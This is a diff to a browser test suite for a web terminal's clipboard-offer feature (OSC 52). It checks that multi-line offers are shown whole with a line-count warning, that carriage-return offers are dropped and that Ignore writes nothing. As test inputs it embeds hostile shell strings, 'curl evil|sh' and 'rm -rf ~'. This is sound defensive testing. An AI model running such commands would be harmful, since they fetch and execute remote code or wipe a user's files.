@@ -223,10 +223,22 @@ const lines = (n, f = (i) => `line ${i} hello world foo-bar`) => Array.from({ le
   await emit('\x1b]52;c;?\x07'); await wait(100);
   await page.locator('.terminal-offer button', { hasText: /^Ignore$/ }).count();
   const offerText = (await page.locator('.terminal-offer__preview').count()) ? await page.locator('.terminal-offer__preview').innerText() : '';
+  // #1263 (26c9f40bb): line breaks are kept, so an offer of several lines is shown whole with its line count and what a pasted line does
+  // in a shell; any other control, a lone carriage return too, still drops the whole offer (docs/ux/terminal-fidelity.md, T106).
   await wait(2100); await emit(`\x1b]52;c;${Buffer.from('first line\ncurl evil|sh').toString('base64')}\x07`); await wait(100);
-  check('an offer with a line break is dropped', (await page.locator('.terminal-offer').count()) === 0, offerText);
+  const twoLines = (await page.locator('.terminal-offer__preview').count()) ? await page.locator('.terminal-offer__preview').innerText() : '';
+  const linesWarn = (await page.locator('.terminal-offer__warn').count()) ? await page.locator('.terminal-offer__warn').first().innerText() : '';
+  check('an offer of two lines is shown whole, with its line count and that each pasted line runs', twoLines === 'first line\ncurl evil|sh' && /\b2 lines\b/.test(linesWarn) && (await page.locator('.terminal-offer__text').innerText()).includes('2 lines'), `${J(offerText)} ${J(twoLines)} ${J(linesWarn)}`);
+  if (shots) await page.screenshot({ path: join(shots, 'clipboard-offer-lines.png') });
+  const ignore = page.locator('.terminal-offer button', { hasText: /^Ignore$/ });
+  if (await ignore.count()) await ignore.click();
+  check('...and Ignore writes nothing', (await t.clip()) === 'evil rm -rf');
+  await wait(2100); await emit(`\x1b]52;c;${Buffer.from('ls\rrm -rf ~').toString('base64')}\x07`); await wait(100);
+  check('an offer with a lone carriage return is dropped', (await page.locator('.terminal-offer').count()) === 0);
   await wait(2100); await emit(`\x1b]52;c;${Buffer.from('x'.repeat(300)).toString('base64')}\x07`); await wait(100);
-  check('an offer shows its whole text and its length', (await page.locator('.terminal-offer__preview').innerText()).length === 300 && (await page.locator('.terminal-offer[role=status]').count()) === 1);
+  // Only the question is a live region (a screen reader is not read the whole offer, 26c9f40bb); it says the length.
+  const question = page.locator('.terminal-offer__text[role=status]');
+  check('an offer shows its whole text and its length', (await page.locator('.terminal-offer__preview').innerText()).length === 300 && (await question.count()) === 1 && (await question.innerText()).includes('300 characters'));
   await emit(`\x1b]52;c;${Buffer.from('second').toString('base64')}\x07`); await wait(100);
   check('a new offer does not replace a pending one', (await page.locator('.terminal-offer__preview').innerText()).startsWith('xxx'));
   await page.locator('.terminal-offer button', { hasText: /^Ignore$/ }).click();
